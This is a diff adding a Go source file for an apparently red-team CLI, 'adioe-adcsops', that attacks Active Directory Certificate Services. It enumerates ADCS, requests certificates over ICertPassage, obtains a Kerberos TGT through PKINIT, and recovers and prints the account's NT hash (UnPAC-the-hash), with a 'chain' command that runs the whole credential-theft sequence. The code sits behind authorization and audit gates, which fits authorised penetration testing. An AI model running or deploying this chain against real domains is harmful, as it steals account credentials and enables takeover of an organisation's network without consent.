@@ -1,0 +1,268 @@
+// Package adcsops implements the adioe-adcsops CLI: ADCS enumeration, certificate
+// request via ICertPassage, PKINIT TGT retrieval + UnPAC-the-hash, and the
+// end-to-end certificate chain. All capabilities run through the operate
+// policy/audit envelope.
+package adcsops
+
+import (
+	"flag"
+	"fmt"
+	"io"
+	"strings"
+
+	"github.com/Ganron007/AD-IOE/internal/adapters/kerberos"
+	"github.com/Ganron007/AD-IOE/internal/adapters/rpc"
+	"github.com/Ganron007/AD-IOE/internal/cli"
+	"github.com/Ganron007/AD-IOE/internal/core/model"
+	"github.com/Ganron007/AD-IOE/internal/core/policy"
+	corews "github.com/Ganron007/AD-IOE/internal/core/workspace"
+	"github.com/Ganron007/AD-IOE/internal/packs/operate/internal/oprun"
+)
+
+func Run(args []string, stdout, stderr io.Writer) int {
+	if len(args) == 0 {
+		usage(stderr)
+		return cli.ExitUsage
+	}
+	switch args[0] {
+	case "enum":
+		return runADCSInventory(args[1:], false, stdout, stderr)
+	case "posture":
+		return runADCSInventory(args[1:], true, stdout, stderr)
+	case "request":
+		return runRequest(args[1:], stdout, stderr)
+	case "pkinit":
+		return runPKINIT(args[1:], stdout, stderr)
+	case "chain":
+		return runChain(args[1:], stdout, stderr)
+	case "version", "--version", "-v":
+		fmt.Fprintf(stdout, "adioe-adcsops %s\n", cli.Version)
+		return cli.ExitOK
+	case "help", "-h", "--help":
+		usage(stdout)
+		return cli.ExitOK
+	default:
+		fmt.Fprintf(stderr, "unknown command %q\n\n", args[0])
+		usage(stderr)
+		return cli.ExitUsage
+	}
+}
+
+func usage(w io.Writer) {
+	fmt.Fprint(w, `adioe-adcsops — ADCS operations (operate; engagement workspace required)
+
+Usage:
+  adioe-adcsops enum    [flags] --dc <host>
+  adioe-adcsops posture [flags] --dc <host>
+  adioe-adcsops request [flags] --dc <host> --ca <CA> --template <T> --cert-out <f> --key-out <f>
+  adioe-adcsops pkinit  [flags] --dc <host> (--cert <f> --key <f> | --pfx <f> [--pfx-password <pw>])
+  adioe-adcsops chain   [flags] --dc <host> --ca <CA> --template <T> --cert-out <f> --key-out <f>
+  adioe-adcsops version
+
+Common flags: -w/--workspace <engagement>, --authorized, --dry-run, --dc <host>,
+  -u/-p/-d/-H auth flags, --realm <REALM>, --json.
+Exit codes: 0 ok, 1 error, 2 usage, 3 policy denied, 4 verification failed.
+`)
+}
+
+func newFlagSet(name, usageLine string, stderr io.Writer) *flag.FlagSet {
+	fs := flag.NewFlagSet(name, flag.ContinueOnError)
+	fs.SetOutput(stderr)
+	fs.Usage = func() { fmt.Fprintln(stderr, usageLine) }
+	return fs
+}
+
+type common struct {
+	auth                                         cli.AuthFlags
+	wsDir                                        string
+	authorized                                   bool
+	dryRun                                       bool
+	confirmed                                    bool
+	realm                                        string
+	port                                         int
+	jsonOut                                      bool
+	ca, template, certOut, keyOut, certIn, keyIn string
+}
+
+func register(fs *flag.FlagSet, c *common) {
+	c.auth.Register(fs)
+	fs.StringVar(&c.wsDir, "workspace", "", "engagement workspace directory")
+	fs.StringVar(&c.wsDir, "w", "", "engagement workspace directory (alias)")
+	fs.BoolVar(&c.authorized, "authorized", false, "explicit authorization")
+	fs.BoolVar(&c.dryRun, "dry-run", false, "policy gate + audit only, no network I/O")
+	fs.BoolVar(&c.confirmed, "confirm", false, "confirm destructive action")
+	fs.StringVar(&c.realm, "realm", "", "Kerberos realm (default upper(domain))")
+	fs.IntVar(&c.port, "port", 0, "SMB port for ICertPassage (default 445)")
+	fs.BoolVar(&c.jsonOut, "json", false, "JSON output")
+	fs.StringVar(&c.ca, "ca", "", "CA name")
+	fs.StringVar(&c.template, "template", "", "certificate template name")
+	fs.StringVar(&c.certOut, "cert-out", "", "output certificate PEM path")
+	fs.StringVar(&c.keyOut, "key-out", "", "output private key PEM path")
+	fs.StringVar(&c.certIn, "cert", "", "certificate PEM path")
+	fs.StringVar(&c.keyIn, "key", "", "private key PEM path")
+}
+
+func approvedHost(approved []policy.Endpoint, fallback string) string {
+	if len(approved) == 0 {
+		return fallback
+	}
+	return approved[0].DialHost()
+}
+
+func ldapEndpoint(host string, port int, useLDAPS bool) policy.Endpoint {
+	if port == 0 {
+		if useLDAPS {
+			port = 636
+		} else {
+			port = 389
+		}
+	}
+	return policy.Endpoint{Host: host, Port: port}
+}
+
+func ldapDialHost(approved []policy.Endpoint, fallback string, auth cli.AuthFlags) string {
+	if (auth.LDAPS || auth.StartTLS) && !auth.Insecure {
+		return ""
+	}
+	if len(approved) == 0 {
+		return ""
+	}
+	if approved[0].DialHost() == fallback {
+		return ""
+	}
+	return approved[0].DialHost()
+}
+
+func tcpEndpoint(host string, port int, defaultPort int) policy.Endpoint {
+	if port == 0 {
+		port = defaultPort
+	}
+	return policy.Endpoint{Host: host, Port: port}
+}
+
+func (c *common) realmValue() string {
+	if strings.TrimSpace(c.realm) != "" {
+		return strings.ToUpper(strings.TrimSpace(c.realm))
+	}
+	return strings.ToUpper(strings.TrimSpace(c.auth.Domain))
+}
+
+func capFor(id, summary, risk string, mutation model.Mutation) policy.Capability {
+	return policy.Capability{ID: id, Tool: "adioe-adcsops", Pillar: policy.PillarOperate, Summary: summary, Mutation: mutation, TargetKinds: []string{"ldap", "smb", "kdc"}, RequiresEngagement: true, RequiresScope: true, Risk: risk}
+}
+
+func runRequest(args []string, stdout, stderr io.Writer) int {
+	fs := newFlagSet("request", "usage: adioe-adcsops request [flags] --dc <host> --ca <CA> --template <T> --cert-out <f> --key-out <f>", stderr)
+	var c common
+	register(fs, &c)
+	cn := fs.String("cn", "", "subject common name (default username)")
+	if err := cli.ParseInterspersed(fs, args); err != nil {
+		return cli.ExitUsage
+	}
+	if fs.NArg() != 0 || strings.TrimSpace(c.auth.DC) == "" || strings.TrimSpace(c.ca) == "" || strings.TrimSpace(c.template) == "" || strings.TrimSpace(c.certOut) == "" || strings.TrimSpace(c.keyOut) == "" {
+		fmt.Fprintln(stderr, "error: --dc, --ca, --template, --cert-out and --key-out are required")
+		return cli.ExitUsage
+	}
+	host := strings.TrimSpace(c.auth.DC)
+	reqPort := c.port
+	if reqPort == 0 {
+		reqPort = 445
+	}
+	opts := rpc.CertRequestOptions{Host: host, Port: reqPort, Domain: c.auth.Domain, User: c.auth.User, Password: c.auth.Password, Hashes: c.auth.Hashes, CAName: c.ca, Template: c.template, CommonName: *cn, OutCertPath: c.certOut, OutKeyPath: c.keyOut}
+	return oprun.ExecutePinned(oprun.Spec{
+		Capability:   capFor("operate.adcsops.request", "Request a certificate via ICertPassage", "high", model.MutationWrite),
+		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun, Targets: []string{host},
+		Endpoints: []policy.Endpoint{tcpEndpoint(host, reqPort, 445)}, Args: args,
+	}, stdout, stderr, func(w *corews.Workspace, approved []policy.Endpoint) (string, []string, error) {
+		opts.Host = approvedHost(approved, host)
+		if _, err := rpc.RequestCertificate(opts); err != nil {
+			return "", nil, err
+		}
+		return fmt.Sprintf("certificate written to %s (key %s)", c.certOut, c.keyOut), []string{c.certOut, c.keyOut}, nil
+	})
+}
+
+func runPKINIT(args []string, stdout, stderr io.Writer) int {
+	fs := newFlagSet("pkinit", "usage: adioe-adcsops pkinit [flags] --dc <host> --cert <f> --key <f>", stderr)
+	var c common
+	register(fs, &c)
+	out := fs.String("out", "", "save TGT ccache")
+	fs.StringVar(out, "o", "", "save TGT ccache (alias)")
+	pfx := fs.String("pfx", "", "PKCS#12/PFX certificate bundle")
+	pfxPassword := fs.String("pfx-password", "", "PFX password")
+	if err := cli.ParseInterspersed(fs, args); err != nil {
+		return cli.ExitUsage
+	}
+	if fs.NArg() != 0 || strings.TrimSpace(c.auth.DC) == "" {
+		fmt.Fprintln(stderr, "error: --dc is required")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(*pfx) == "" && (strings.TrimSpace(c.certIn) == "" || strings.TrimSpace(c.keyIn) == "") {
+		fmt.Fprintln(stderr, "error: --cert and --key, or --pfx, are required")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(c.auth.User) == "" || c.realmValue() == "" {
+		fmt.Fprintln(stderr, "error: -u/--user and realm (-d/--domain or --realm) are required")
+		return cli.ExitUsage
+	}
+	host := strings.TrimSpace(c.auth.DC)
+	opts := kerberos.PKINITOptions{Username: c.auth.User, Realm: c.realmValue(), KDC: host, CertPath: c.certIn, KeyPath: c.keyIn, PFXPath: *pfx, PFXPassword: *pfxPassword, OutCCache: *out}
+	return oprun.ExecutePinned(oprun.Spec{
+		Capability:   capFor("operate.adcsops.pkinit", "Obtain a TGT via PKINIT and unhide the NT hash", "high", model.MutationWrite),
+		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun, Targets: []string{host},
+		Endpoints: []policy.Endpoint{tcpEndpoint(host, 0, 88)}, Args: args,
+	}, stdout, stderr, func(w *corews.Workspace, approved []policy.Endpoint) (string, []string, error) {
+		opts.KDC = approvedHost(approved, host)
+		hash, err := kerberos.PKINITGetTGT(opts)
+		if err != nil {
+			return "", nil, err
+		}
+		fmt.Fprintf(stdout, "nt_hash: %s\n", hash)
+		return fmt.Sprintf("PKINIT TGT obtained for %s@%s (NT hash printed to stdout)", c.auth.User, c.realmValue()), nil, nil
+	})
+}
+
+func runChain(args []string, stdout, stderr io.Writer) int {
+	fs := newFlagSet("chain", "usage: adioe-adcsops chain [flags] --dc <host> --ca <CA> --template <T> --cert-out <f> --key-out <f>", stderr)
+	var c common
+	register(fs, &c)
+	cn := fs.String("cn", "", "subject common name (default username)")
+	out := fs.String("out", "", "save TGT ccache")
+	fs.StringVar(out, "o", "", "save TGT ccache (alias)")
+	if err := cli.ParseInterspersed(fs, args); err != nil {
+		return cli.ExitUsage
+	}
+	if fs.NArg() != 0 || strings.TrimSpace(c.auth.DC) == "" || strings.TrimSpace(c.ca) == "" || strings.TrimSpace(c.template) == "" || strings.TrimSpace(c.certOut) == "" || strings.TrimSpace(c.keyOut) == "" {
+		fmt.Fprintln(stderr, "error: --dc, --ca, --template, --cert-out and --key-out are required")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(c.auth.User) == "" || c.realmValue() == "" {
+		fmt.Fprintln(stderr, "error: -u/--user and realm (-d/--domain or --realm) are required")
+		return cli.ExitUsage
+	}
+	host := strings.TrimSpace(c.auth.DC)
+	reqPort := c.port
+	if reqPort == 0 {
+		reqPort = 445
+	}
+	reqOpts := rpc.CertRequestOptions{Host: host, Port: reqPort, Domain: c.auth.Domain, User: c.auth.User, Password: c.auth.Password, Hashes: c.auth.Hashes, CAName: c.ca, Template: c.template, CommonName: *cn, OutCertPath: c.certOut, OutKeyPath: c.keyOut}
+	pkOpts := kerberos.PKINITOptions{Username: c.auth.User, Realm: c.realmValue(), KDC: host, CertPath: c.certOut, KeyPath: c.keyOut, OutCCache: *out}
+	return oprun.ExecutePinned(oprun.Spec{
+		Capability:   capFor("operate.adcsops.chain", "Certificate request -> PKINIT TGT -> UnPAC-the-hash chain", "high", model.MutationWrite),
+		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun, Targets: []string{host},
+		Endpoints: []policy.Endpoint{tcpEndpoint(host, reqPort, 445), tcpEndpoint(host, 0, 88)}, Args: args,
+	}, stdout, stderr, func(w *corews.Workspace, approved []policy.Endpoint) (string, []string, error) {
+		pinned := approvedHost(approved, host)
+		reqOpts.Host = pinned
+		pkOpts.KDC = pinned
+		if _, err := rpc.RequestCertificate(reqOpts); err != nil {
+			return "", nil, err
+		}
+		hash, err := kerberos.PKINITGetTGT(pkOpts)
+		if err != nil {
+			return "", []string{c.certOut, c.keyOut}, err
+		}
+		fmt.Fprintf(stdout, "nt_hash: %s\n", hash)
+		return fmt.Sprintf("ADCS chain completed for %s@%s (NT hash printed to stdout)", c.auth.User, c.realmValue()), []string{c.certOut, c.keyOut}, nil
+	})
+}
